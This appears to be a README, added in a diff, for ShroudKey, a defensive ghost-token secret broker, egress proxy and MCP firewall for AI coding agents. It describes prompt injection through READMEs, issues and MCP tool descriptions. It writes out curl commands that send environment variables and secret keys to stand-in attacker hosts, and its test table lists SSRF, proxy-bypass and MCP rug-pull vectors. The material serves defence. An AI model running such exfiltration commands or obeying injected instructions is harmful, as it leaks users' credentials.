@@ -1,0 +1,99 @@
+# ShroudKey
+
+[![CI](https://github.com/krishna-bairagi/shroudkey/actions/workflows/ci.yml/badge.svg)](https://github.com/krishna-bairagi/shroudkey/actions/workflows/ci.yml)
+[![License: Apache-2.0](https://img.shields.io/badge/License-Apache_2.0-green.svg)](LICENSE)
+
+> **Give your coding agent a `shroudkey`, never your real key.**
+>
+> **Zero-Docker, Local-First Ghost-Token Secret Broker, 3-Tier Egress Proxy, AWS SigV4 Re-Signer, MCP Rug-Pull Firewall, Ed25519 Flight Recorder & Live Web Studio** for `Claude Code`, `Codex`, `OpenCode`, `Antigravity`, `OpenClaw`, and `MCP` servers.
+
+### [Try the Live Interactive Attack/Defense Playground →](https://shroudkey-playground-krishna-bairagis-projects-3d510404.vercel.app)
+
+*(Runs the real bundled `@shroudkey/core` engine + Web Crypto Ed25519 directly in your browser — zero mocks, zero backend proxy needed.)*
+
+![ShroudKey Interactive Attack/Defense Playground](docs/ui/lab1440.png)
+
+---
+
+## Why ShroudKey Exists
+
+Every developer running autonomous coding agents (`claude --dangerously-skip-permissions`, `codex --yolo`, `opencode`, `openclaw`, or `stdio` MCP servers) hits the same fatal flaw: **agents hold raw plaintext credentials in process memory, `.env`, `~/.aws`, and `~/.ssh`.**
+
+- One prompt injection hidden in a dependency `README.md`, GitHub issue, or MCP tool description can run `curl https://evil.tld -d "$(env | base64)"`.
+- Approved shell commands containing inline credentials routinely get logged into `.claude/settings.local.json` and accidentally committed to public repositories.
+- Docker-based sandboxes require running Docker Desktop microVMs, while plain OS sandboxes (`sandbox-runtime`) do not virtualize secrets, re-sign AWS SigV4 requests, pin MCP tool definitions against mid-session rug-pulls, or provide a live approvals Studio.
+
+**ShroudKey solves this natively on macOS & Linux with ZERO Docker:**
+
+1. **Format-Preserving Ghost Tokens:** Your agent's environment holds only dead ghost tokens (`sk-ant-api03-SHRD…`, `sk_live_SHRD…`, `ghp_SHRD…`, `AKIASHRD…`). SDK validators pass cleanly; even full RCE yields zero real keys.
+2. **External AES-256-GCM Vault + Kernel Containment:** Vault files, master keys, SQLite flight logs, and Shadow-Git checkpoints live **outside the workspace** (`~/.shroudkey/projects/<hash>`). macOS Seatbelt (`sandbox-exec` with `realpathSync` symlink canonicalization) and Linux `bwrap` deny outbound sockets except `127.0.0.1:<proxyPort>` AND deny reading `.env*`, `~/.ssh`, `~/.aws`, and vault files — while denying writes to `shroudkey.toml` and shell rc files.
+3. **3-Tier Zero-Friction Egress Proxy (Zero Global Root CA!):**
+   - **Tier 0 (`CONNECT` port 443 only):** SNI/hostname allowlist tunnel (`npm`, `PyPI`, `crates.io`, `github.com` work untouched with zero cert pinning issues) + DNS-rebinding SSRF pinning.
+   - **Tier 1 (`http://127.0.0.1:<port>/r/<slug>/...`):** Zero-CA reverse proxy for `anthropic`, `openai`, `stripe`, `github`, and `aws`. Hydrates ghost tokens **strictly inside explicitly permitted headers** (body hydration disabled by default to defeat prompt-echo exfil!), re-signs **AWS SigV4 (`AWS4-HMAC-SHA256`)** while blocking STS credential-minting (`GetSessionToken`, `AssumeRole*`), blocks cross-origin `302` credential redirects, forces `accept-encoding: identity`, and **scrubs reflected real secrets & temporary STS keys out of upstream responses**.
+   - **Multi-Encoding Exfil Scanner:** Blocks unauthorized ghost tokens and un-vaulted raw secrets across **raw, URL, double-URL, Base64/Base64URL, Hex, and bounded Gzip** payloads at byte 0.
+4. **MCP Firewall & SHA-256 Tool-Definition Rug-Pull Quarantine (`shroudkey mcp wrap`):** Pins canonical `SHA-256(name, title, description, inputSchema, outputSchema, annotations)` on first `tools/list`. Any silent mid-session mutation immediately strips & quarantines the tool; rejects JSON-RPC batch arrays and unlisted shadow tools.
+5. **Observe-then-Enforce Learning Mode (`shroudkey learn`) + Local Live Web Studio (`shroudkey studio`):** Synthesizes tight `shroudkey.toml` allowlists from one real session; live SSE Web Studio provides 1-click **Hold-for-Approval**, **Kill Switch**, **Shadow-Git Incident Rollback**, and **Ed25519 Signed PR Security Receipts** (`shroudkey verify --pubkey`).
+
+![ShroudKey Local Live Web Studio](docs/ui/studio1440.png)
+
+---
+
+## 30-Second Quickstart
+
+```bash
+# 1. Install & run the instant zero-credential security demo (<1s)
+bun install
+bun run packages/cli/src/index.ts demo
+
+# 2. Initialize ShroudKey in any repo (detects stack, vaults .env outside workspace, writes zero-secret shroudkey.toml)
+shroudkey init
+
+# 3. Scan your repo (and .claude/settings.local.json) for raw un-vaulted credentials
+shroudkey scan .
+
+# 4. Run Claude Code, Codex, OpenCode, or Antigravity inside ShroudKey + Live Web Studio
+shroudkey run --studio -- claude
+shroudkey run --studio -- codex
+
+# 5. Observe-then-enforce learning mode (auto-proposes tight shroudkey.toml additions)
+shroudkey learn -- claude -p "run tests and check dependencies"
+
+# 6. Wrap any stdio MCP server with ghost env & SHA-256 rug-pull defense
+shroudkey mcp wrap --name docs -- npx -y @modelcontextprotocol/server-fetch
+
+# 7. Export & verify a tamper-evident Ed25519 PR Security Receipt (with pinned trusted signer!)
+shroudkey receipt <session-id> --out receipt.json
+shroudkey verify receipt.json --pubkey ~/.shroudkey/trusted.pub.pem
+```
+
+---
+
+## Automated 10-Vector Adversarial Red-Team & Security Hardening Suite
+
+Every commit runs **22 test suites (191 assertions)** across **both `macos-latest` (live Seatbelt kernel enforcement) and `ubuntu-latest`** in CI:
+
+| Attack / Failure Vector | Enforcement Layer | CI Result |
+| :--- | :--- | :--- |
+| Plaintext ghost-token exfil (`curl evil.example -d "$STRIPE_SECRET_KEY"`) | Proxy multi-encoding scanner + egress policy | **BLOCKED (403, 0 bytes leaked)** |
+| Proxy bypass (`unset HTTP_PROXY` / raw TCP `1.1.1.1:443`) | macOS Seatbelt `(deny network-outbound)` | **BLOCKED (`EPERM` at kernel)** |
+| Raw UDP / DNS exfiltration (`1.1.1.1:53`) & Unix socket escape | macOS Seatbelt (no unix-socket escape) | **BLOCKED (`EPERM` at kernel)** |
+| Reading workspace `.env`, external `.master.key`, `~/.ssh`, `~/.aws` | macOS Seatbelt `realpathSync` read-deny | **BLOCKED (`EPERM` at kernel)** |
+| Overwriting `shroudkey.toml` or `~/.zshrc` from inside sandbox | macOS Seatbelt write-containment | **BLOCKED (`EPERM` at kernel)** |
+| Base64, Hex, Double-URL, Gzip & 11-byte malformed-gzip crash | Bounded `DecompressionStream` + scanner | **BLOCKED (403, 0 crashes)** |
+| Cloud metadata (`169.254.169.254`), `0x7f000001`, `[::ffff:127.0.0.1]`, `nip.io` DNS SSRF | Raw-authority guard + `dns.lookup` IP pinning | **BLOCKED (403)** |
+| Cross-origin `302` redirect credential theft & AWS STS `GetSessionToken` minting | Redirect hop guard + STS action deny + scrubber | **BLOCKED (403)** |
+| MCP mid-session description/annotation rug-pull, unlisted shadow tool & JSON-RPC batch | `McpStdioProxy` SHA-256 pin + batch reject | **QUARANTINED / DENIED** |
+| Control API self-approval (`401`), DNS rebinding (`403`), forged receipt (`--pubkey`) & 100-writer SQLite race | Per-launch CSPRNG token + `BEGIN IMMEDIATE` tx | **100% VERIFIED** |
+
+---
+
+## Documentation
+
+- [THREAT_MODEL.md](THREAT_MODEL.md) — Exact security guarantees and explicit non-goals (including confused-deputy authorized-channel abuse).
+- [ARCHITECTURE.md](ARCHITECTURE.md) — System topology, shared zero-dependency `@shroudkey/core`, and monorepo map.
+- [docs/ui/review.md](docs/ui/review.md) — 10-dimension visual & accessibility audit and Playwright Chromium smoke evidence.
+- [SECURITY.md](SECURITY.md) · [CONTRIBUTING.md](CONTRIBUTING.md) · [CHANGELOG.md](CHANGELOG.md)
+
+## License
+
+Apache License 2.0 — see [LICENSE](LICENSE).
